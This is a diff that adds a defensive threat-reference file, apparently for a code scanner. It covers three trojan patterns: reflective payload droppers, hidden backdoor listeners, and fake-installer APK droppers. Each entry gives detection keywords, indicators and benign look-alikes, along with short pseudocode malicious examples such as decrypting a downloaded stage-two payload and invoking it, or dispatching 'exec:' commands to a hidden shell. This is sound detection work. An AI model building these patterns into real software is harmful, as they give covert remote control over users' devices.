@@ -1,0 +1,44 @@
+# ByteLab Threat Reference Module: Trojans & Backdoors
+# Inert documentation, behavioral indicators, pseudocode, and benign disambiguation.
+
+[ENTRY]
+ID=TROJ-001
+TITLE=Dynamic Secondary Payload Dropper & Reflective Execution
+CATEGORY=TROJAN_BACKDOOR
+DEFAULT_SEVERITY=CRITICAL
+KEYWORDS=DexClassLoader,PathClassLoader,InMemoryDexClassLoader,Assembly.Load,VirtualAlloc,LoadLibrary,eval(,exec(
+DESCRIPTION=Downloads or decodes an opaque secondary binary/bytecode payload at runtime and loads it reflectively into memory, bypassing static manifest or store review checks.
+INDICATORS=Network download or Base64/XOR decryption flowing directly into DexClassLoader, Assembly.Load(byte[]), or executable memory allocation.
+MALICIOUS_EXAMPLE=byte[] stage2 = XorDecrypt(HttpGetBytes(c2Url), 0x5A); Assembly.Load(stage2).EntryPoint.Invoke(null, null); // Inert pseudocode
+BENIGN_EXAMPLE=Modular plugin host or scripting engine loading verified signed modules from read-only application assets.
+LEGITIMATE_EXPLANATIONS=Legitimate app bundles, hotfix frameworks in enterprise environments, or educational bytecode runners.
+RECOMMENDATION=Trace the origin of the loaded byte array; any remotely fetched or XOR-obfuscated payload warrants High/Critical review.
+[/ENTRY]
+
+[ENTRY]
+ID=TROJ-002
+TITLE=Hidden Backdoor Command Listener
+CATEGORY=TROJAN_BACKDOOR
+DEFAULT_SEVERITY=CRITICAL
+KEYWORDS=HttpListener,ServerSocket,TcpListener,ngrok,localtunnel,serveo,backdoor,shell_exec
+DESCRIPTION=Opens a local listening port or reverse tunnel inside an unrelated utility app to accept unauthenticated remote commands or file-transfer requests.
+INDICATORS=Embedded command dispatcher (`switch(cmd) { case "exec": ... case "upload": ... }`) listening on sockets inside an app that advertises simple offline features.
+MALICIOUS_EXAMPLE=var cmd = reader.ReadLine(); if (cmd.StartsWith("exec:")) RunHiddenShell(cmd.Substring(5)); // Inert pseudocode
+BENIGN_EXAMPLE=Local development hot-reload server or loopback IPC server bound strictly to 127.0.0.1 with session tokens.
+LEGITIMATE_EXPLANATIONS=Local WebSocket preview servers for IDEs, Cast receivers, or loopback debugging bridges.
+RECOMMENDATION=Check bind address (0.0.0.0 vs 127.0.0.1), authentication checks, and command capabilities exposed by the listener.
+[/ENTRY]
+
+[ENTRY]
+ID=TROJ-003
+TITLE=Fake Installer / Masquerading Package Dropper
+CATEGORY=TROJAN_BACKDOOR
+DEFAULT_SEVERITY=HIGH
+KEYWORDS=REQUEST_INSTALL_PACKAGES,PackageInstaller,ACTION_INSTALL_PACKAGE,assets/,payload.apk,update.apk
+DESCRIPTION=Presents deceptive system-update UI prompts to persuade users into installing a secondary APK unpacked from encrypted assets or fetched from an untrusted host.
+INDICATORS=Bundled hidden APK/DEX inside assets/ paired with custom fake update prompt strings and package installation intents.
+MALICIOUS_EXAMPLE=unpackXorAsset("theme_cache.bin", outApk); launchPackageInstaller(outApk); // Inert pseudocode
+BENIGN_EXAMPLE=Official open-source app store client verifying package signatures and SHA-256 hashes before launching the OS installer.
+LEGITIMATE_EXPLANATIONS=Enterprise MDM installers or verified package managers with cryptographic verification and transparent user consent.
+RECOMMENDATION=Inspect embedded archives/assets for disguised APKs and verify cryptographic verification before any install trigger.
+[/ENTRY]
